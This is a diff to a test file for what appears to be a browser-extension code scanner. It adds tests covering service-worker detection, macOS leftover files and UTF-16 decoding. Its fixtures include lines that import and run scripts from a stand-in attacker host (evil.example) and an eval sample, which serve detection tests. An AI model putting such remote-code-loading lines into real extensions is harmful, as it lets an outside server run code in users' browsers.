@@ -51,7 +51,10 @@ describe('browser control', () => {
 describe('hard fails', () => {
   it('fails remote imports and importScripts', () => {
     expect(run({ 'a.js': 'import("https://evil.example/x.js")' }).hardFails[0]?.label).toBe('Runs code it downloads');
-    expect(run({ 'a.js': 'importScripts("https://evil.example/x.js")' }).hardFails[0]?.label).toBe('Runs code it downloads');
+    const worker = { 'w.js': 'importScripts("https://evil.example/x.js")' };
+    expect(run({ ...worker, 'manifest.json': '{"background":{"service_worker":"w.js"}}' }).hardFails[0]?.label).toBe('Runs code it downloads');
+    // Nothing starts this file, like the Firebase push worker some extensions leave behind.
+    expect(run({ ...worker, 'manifest.json': '{}' }).hardFails).toEqual([]);
   });
 
   it('fails injecting a remote script tag', () => {
@@ -98,5 +101,15 @@ describe('other findings', () => {
     expect(labels(r)).toEqual(['Binary code']);
     expect(r.unreadable).toEqual(['bad.js']);
     expect(r.scripts).toBe(1);
+  });
+
+  it('does not count data or macOS leftovers as unreadable scripts', () => {
+    const files = new Map([['data.js', strToU8('{\n "a": [1] }')], ['._bg.js', new Uint8Array([0, 5, 0x16, 7, 0, 2])]]);
+    expect(analyseCode(files, [])).toMatchObject({ unreadable: [], scripts: 1 });
+  });
+
+  it('reads UTF-16 scripts', () => {
+    const utf16 = new Uint8Array(new Uint16Array(Array.from('\ufeffeval(x)', (c) => c.charCodeAt(0))).buffer);
+    expect(labels(analyseCode(new Map([['a.js', utf16]]), []))).toEqual(['Code built from data']);
   });
 });
